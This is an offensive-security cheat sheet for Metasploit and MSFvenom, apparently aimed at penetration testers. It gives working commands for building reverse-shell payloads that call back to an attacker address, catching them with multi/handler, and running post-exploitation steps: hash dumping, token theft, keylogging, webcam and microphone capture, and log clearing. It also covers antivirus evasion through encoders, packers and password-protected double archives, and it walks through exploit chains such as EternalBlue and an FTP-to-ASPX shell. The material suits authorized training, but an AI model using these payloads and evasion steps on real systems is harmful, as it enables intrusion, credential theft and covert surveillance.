@@ -1,0 +1,288 @@
+==================================================================
+METASPLOIT & MSFVENOM -- CHEAT SHEET
+msfconsole | Meterpreter | MSFvenom | Encoders | AV Evasion
+==================================================================
+
+# --- Mindset ---
+# A module is a force-multiplier, not a substitute for understanding -- read `info`
+# before `run`. Audit side effects (dropped files, registry/log changes) before
+# firing anything at a client network. If a module can't do it, that doesn't mean
+# nothing can.
+
+##################################################################
+# 1. FRAMEWORK LAYOUT
+##################################################################
+# /usr/share/metasploit-framework/
+#   data/ lib/ documentation/   -> core engine + docs
+#   modules/                    -> auxiliary/ evasion/ exploits/ nops/ payloads/ post/ encoders/
+#   plugins/                    -> .rb add-ons (nessus, sqlmap, openvas, msgrpc) -- loaded with `load`
+#   scripts/                    -> meterpreter/ ps/ resource/ shell/ helper scripts
+#   tools/                      -> context, dev, exploit, hardware, memdump, modules, password, payloads, recon
+
+##################################################################
+# 2. MSFCONSOLE FUNDAMENTALS
+##################################################################
+msfconsole           # with banner
+msfconsole -q        # quiet, no splash art
+
+search <keyword>              # search modules by name/CVE/platform
+use <#|path>                  # select a module
+info                           # full description, author, refs, targets -- READ FIRST
+options / show options         # list required/optional params
+set <OPT> <val>                # set a param for the current module only
+setg <OPT> <val>                # set a param GLOBALLY (persists across module switches)
+show targets                    # OS/version-specific targets for the loaded exploit
+set target <#>                  # pin a specific target instead of Automatic
+run / exploit                   # fire the module
+exploit -j                      # fire as a background job (e.g. a listener)
+grep <str> <cmd>                 # filter any command's output, chainable
+ifconfig                          # check your own attacker IP for LHOST
+
+# module path anatomy: exploit/windows/smb/psexec = type/platform/service/tool
+
+# Search -> select -> configure -> fire:
+msf6 > search smb
+msf6 > use 56                                   # by search index number
+msf6 exploit(windows/smb/psexec) > options
+msf6 exploit(windows/smb/psexec) > set RHOSTS <target>
+msf6 exploit(windows/smb/psexec) > set LHOST <attacker>
+msf6 exploit(windows/smb/psexec) > exploit
+
+##################################################################
+# 3. TARGETS & PAYLOAD TYPES
+##################################################################
+# Single:   exploit + full shellcode, one blob (e.g. windows/shell_bind_tcp)
+# Stager:   small reliable first-stage, opens the channel back (reverse/bind/findtag/passivex)
+# Stage:    downloaded over the stager's channel, no size limit (Meterpreter/VNC live here)
+# -- a "/" in the payload name marks Stager+Stage, e.g. windows/shell/bind_tcp
+
+# Common Windows payloads:
+generic/shell_reverse_tcp          # generic multi-use plain reverse shell
+windows/x64/exec                   # execute one arbitrary command
+windows/x64/shell_reverse_tcp      # stageless single reverse shell
+windows/x64/shell/reverse_tcp      # stager+stage reverse shell
+windows/x64/meterpreter/<xfer>     # Meterpreter + transport variety
+windows/x64/powershell/<xfer>      # interactive PowerShell session
+
+# Filter payloads to what you need:
+msf6 exploit(...) > grep meterpreter grep reverse_tcp show payloads
+msf6 exploit(...) > set payload 15
+
+##################################################################
+# 4. ENCODERS
+##################################################################
+# Adapt payloads across architectures (x64/x86/sparc/ppc/mips), strip bad chars.
+# NOT reliable AV evasion anymore against heuristic/ML engines.
+x86/shikata_ga_nai     # SGN -- polymorphic XOR additive-feedback, the historical gold standard
+generic/none            # no encoding, raw shellcode
+x64/zutto_dekiru        # x64-compatible alternative when SGN (x86-only) doesn't fit
+
+show encoders            # filtered to the currently loaded exploit/payload
+
+##################################################################
+# 5. DATABASE & WORKSPACES
+##################################################################
+sudo systemctl start postgresql
+sudo msfdb init
+msfconsole -q
+msf6 > db_status
+
+workspace                      # list workspaces, * = active
+workspace -a <name>            # add + select
+workspace <name>               # switch
+workspace -d <name>            # delete
+
+db_nmap <flags> <target>        # run nmap, auto-record into active workspace
+db_import <file.xml>            # import external Nmap/Nessus scan
+db_export -f xml backup.xml     # export workspace
+hosts / services                # discovered hosts/services (-a add, -d delete, -o export)
+creds add user:admin password:X realm:WORKGROUP    # store harvested creds (also ntlm:/hash:/ssh-key:)
+loot                             # dumped artifacts (hashes, SAM/shadow, etc.)
+# feed DB data back into modules: set RHOSTS from hosts -R / services -R
+
+##################################################################
+# 6. SESSIONS, JOBS & PLUGINS
+##################################################################
+exploit -j            # run as background job
+jobs -l                # list jobs
+kill <#> / jobs -K      # kill one / kill all
+sessions -l              # list active sessions
+sessions -i <#>           # interact with a session
+sessions -1                # jump into most recent session
+background / bg             # (from Meterpreter) background without killing
+
+load nessus              # load a plugin (lives in .../plugins/*.rb)
+
+##################################################################
+# 7. METERPRETER -- POST-EXPLOIT WORKFLOW (land -> orient -> escalate -> loot)
+##################################################################
+getuid                          # confirm identity (NOT whoami -- that's a shell command)
+sysinfo / ps / getpid             # system recon
+shell                              # drop to native OS shell
+cd / ls / cat / download / upload / search   # filesystem
+ifconfig / netstat / portfwd / route / arp    # networking
+migrate <PID>                      # move into a more stable/privileged process
+steal_token <PID>                   # impersonate a target process's identity
+rev2self / drop_token                 # drop impersonation
+getsystem                              # elevate privileges
+hashdump                                # dump SAM hashes
+lsa_dump_sam / lsa_dump_secrets           # Kiwi/Mimikatz-style dumps (load kiwi first)
+screenshot / webcam_snap / record_mic       # surveillance
+keyscan_start / keyscan_dump / keyscan_stop   # keylogging
+clearev                                        # clear Windows event log
+bg / sessions -i <#>                            # background / switch
+
+# Local Exploit Suggester -- privesc shortcut:
+meterpreter > bg
+msf6 > use post/multi/recon/local_exploit_suggester
+msf6 post(...) > set SESSION <#>
+msf6 post(...) > run
+# -> results are a prioritized shortlist, not a guarantee; work down it
+
+##################################################################
+# 8. MSFVENOM
+##################################################################
+# Anatomy: msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=1337 -f aspx -o reverse_shell.aspx
+# -p   payload path
+# -a / --platform   architecture/platform (usually auto-detected from -p)
+# LHOST/LPORT   callback address
+# -e   encoder (e.g. x86/shikata_ga_nai)
+# -i   encoding iterations
+# -b   bad characters to avoid (e.g. "\x00")
+# -f   output format: exe elf aspx php raw perl war ...
+# -o / >   output filename
+# -l payloads   list every available payload
+
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=1337 -f aspx > reverse_shell.aspx
+msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=8080 -e x86/shikata_ga_nai -f exe -o payload.exe
+msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "\x00" -f perl -e x86/shikata_ga_nai
+
+# catch it:
+msf6 > use multi/handler
+msf6 exploit(multi/handler) > set payload <matching payload>
+msf6 exploit(multi/handler) > set LHOST <ip>; set LPORT <port>
+msf6 exploit(multi/handler) > run
+# IMPORTANT: start the handler BEFORE the payload executes on the target
+
+##################################################################
+# 9. AV EVASION & DETECTION TESTING
+##################################################################
+msf-virustotal -k <API key> -f payload.exe   # NEVER against a real engagement payload (shares hash with every vendor)
+
+# Packers (compress payload + decompression stub into one exe):
+# UPX, The Enigma Protector, MPRESS, Themida, Morphine
+
+# Double-archive trick (defeats content- and extension-based filters):
+rar a ~/test.rar -p ~/payload.js
+mv test.rar test
+rar a test2.rar -p test
+mv test2.rar test2
+
+# Exploit coding hygiene when porting/writing:
+#   randomize offsets in 'Targets' (breaks IDS/IPS signatures)
+#   avoid obvious NOP sleds
+#   test in a sandbox first
+#   strip author comments / ASCII art
+
+# MSF6 hardening baseline (still current):
+#   end-to-end AES Meterpreter encryption, SMBv3 client+encryption
+#   polymorphic Windows shellcode generation
+#   function resolution by ordinal (no plaintext ReflectiveLoader string)
+#   Mimikatz retired -> Kiwi is the maintained successor
+#   MSF5 payloads/sessions are INCOMPATIBLE with MSF6 handlers
+
+##################################################################
+# 10. PORTING & WRITING MODULES
+##################################################################
+searchsploit <keyword>      # look for a PoC already tagged "(Metasploit)"
+# skeleton:
+# class MetasploitModule < Msf::Exploit::Remote
+#   Rank = ExcellentRanking
+#   include Msf::Exploit::Remote::HttpClient
+#   include Msf::Exploit::PhpEXE
+#   include Msf::Auxiliary::Report
+#   def initialize(info={})
+#     super(update_info(info, 'Name' => "...", 'References' => [['CVE','2019-xxxx']],
+#       'Targets' => [[ 'Target vX', {} ]], 'DisclosureDate' => "YYYY-MM-DD"))
+#   end
+#   register_options([ OptString.new('TARGETURI', [true,'Base path','/']) ])
+# end
+# drop into: .../modules/exploits/<platform>/<service>/   -- picked up on next `search`, no restart
+
+##################################################################
+# 11. REFERENCE SIMULATIONS (patterns worth remembering)
+##################################################################
+# EternalBlue (MS17-010): scan -> auxiliary/scanner/smb/smb_ms17_010 -> confirm VULNERABLE
+#   -> exploit/windows/smb/ms17_010_eternalblue -> meterpreter as NT AUTHORITY\SYSTEM directly,
+#   no creds / no privesc chain needed. One of the highest-ROI internal targets when unpatched.
+
+# IIS WebDAV chain: low-priv web shell -> ps to find a higher-priv process -> steal_token <PID>
+#   -> local_exploit_suggester -> local privesc module -> SYSTEM -> hashdump/lsa_dump_secrets.
+#   Token theft alone only laterals to another service account; the suggester is what gets SYSTEM.
+
+# FTP anon -> ASPX -> handler: anonymous FTP write into a shared webroot -> msfvenom .aspx payload
+#   -> ftp put -> start multi/handler FIRST -> browse to the URL to trigger -> session lands as
+#   the IIS app-pool identity. Unencoded stageless payloads can die quickly -- stability, not evasion.
+
+==================================================================
+# MASTER CHEAT SHEET
+==================================================================
+Launch console (quiet)          msfconsole -q
+Search modules                  search <keyword>
+Select a module                 use <#|path>
+Read module info                info
+Show/set options                options / set OPT val / setg OPT val
+Pick a target                   show targets / set target <#>
+Pick a payload                  show payloads / set payload <#|path>
+Filter output                   grep <str> <cmd>
+Fire the exploit                run / exploit / exploit -j (background)
+List / interact with sessions   sessions -l / sessions -i <#>
+List / kill jobs                jobs -l / kill <#> / jobs -K
+Init database                   sudo msfdb init
+Nmap inside msfconsole          db_nmap -sV -sS <target>
+Import/export scans             db_import file.xml / db_export -f xml out.xml
+View hosts/services/creds/loot  hosts / services / creds / loot
+Switch workspace                workspace -a <name> / workspace <name>
+Load a plugin                   load <plugin>
+Get current user (Meterpreter)  getuid
+Drop to native shell            shell
+Migrate process                 migrate <PID>
+Steal a token                   steal_token <PID>
+Elevate privileges              getsystem
+Dump hashes                     hashdump / lsa_dump_sam / lsa_dump_secrets
+Suggest local privescs          use post/multi/recon/local_exploit_suggester
+Build a payload                 msfvenom -p <payload> LHOST=<ip> LPORT=<port> -f <fmt> -o out
+Encode a payload                msfvenom ... -e x86/shikata_ga_nai -i <iterations> -b "\x00"
+List all msfvenom payloads      msfvenom -l payloads
+Set up a catcher for any payload  use multi/handler -> set LHOST/LPORT -> run
+Search ExploitDB from CLI       searchsploit <keyword>
+
+==================================================================
+# DECISION GUIDE
+==================================================================
+
+A known CVE has an existing Metasploit module
+  -> search -> use -> options -> run, straight through msfconsole
+
+No listed exploit fits, but a PoC exists on ExploitDB
+  -> searchsploit, port the script in as a module
+
+You need a standalone file to deliver via upload/email/USB
+  -> msfvenom to the matching format, catch it with multi/handler
+
+You've landed a low-priv shell and aren't sure of the escalation path
+  -> post/multi/recon/local_exploit_suggester
+
+You landed in one service account but need a different one
+  -> ps -> steal_token <PID>
+
+The payload keeps dying or is unstable
+  -> encode it (-e x86/shikata_ga_nai) or switch to a stageless variant
+
+The payload got flagged by AV during testing
+  -> encode -> pack -> double-archive+password (none of this beats modern EDR alone)
+
+You're working multiple hosts / a real engagement
+  -> set up the database + a workspace first; everything else stays organized from there
+
+==================================================================
